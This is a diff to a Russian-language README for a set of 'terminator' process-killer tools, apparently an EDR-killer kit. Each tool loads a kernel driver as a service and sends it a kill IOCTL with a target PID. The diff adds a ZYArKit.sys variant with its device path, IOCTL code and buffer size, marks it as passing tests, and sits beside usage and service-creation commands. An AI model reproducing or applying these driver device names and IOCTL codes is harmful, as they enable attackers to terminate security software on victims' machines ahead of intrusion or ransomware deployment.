@@ -14,6 +14,7 @@
 | `terminator_PoisonX.exe` | `PoisonX.sys` | `\\.\{F8284233-48F4-4680-ADDD-F8284233}` | PASS ×2 |
 | `terminator_wsftprm.exe` | `wsftprm.sys` | `\\.\Warsaw_PM` | PASS (run4) |
 | `terminator_NSecKrnl.exe` | `NSecKrnl.sys` | `\\.\NSecKrnl`, IOCTL `0x2248E0` (QWORD PID; драйвер всегда возвращает `STATUS_UNSUCCESSFUL` → Error 31 в логе — это норма, килл выполняется) | PASS (run5, 12.12.2026) |
+| `terminator_ZYArKit.exe` | `ZYArKit.sys` | `\\.\ZyArk`, IOCTL `0x22CEF0` (буфер 2108 B, PID внутри) | PASS (run6, 12.12.2026) |
 
 Всё работает по одной схеме: драйвер грузится как сервис → `CreateFileW(device)` →
 `DeviceIoControl(IOCTL_KILL, PID)`.
@@ -34,7 +35,7 @@ sc.exe start kvcore
 terminator_kvcore.exe -proc victim.exe
 ```
 
-Прочие сервисные имена: `Alinubx`, `DCRCVDrv`, `eb`, `GoFly64`, `PoisonX`, `wsftprm`, `NSecKrnl`
+Прочие сервисные имена: `Alinubx`, `DCRCVDrv`, `eb`, `GoFly64`, `PoisonX`, `wsftprm`, `NSecKrnl`, `ZyArk`
 (имя сервиса = имя варианта).
 
 После теста: `sc.exe stop <svc> && sc.exe delete <svc>`.
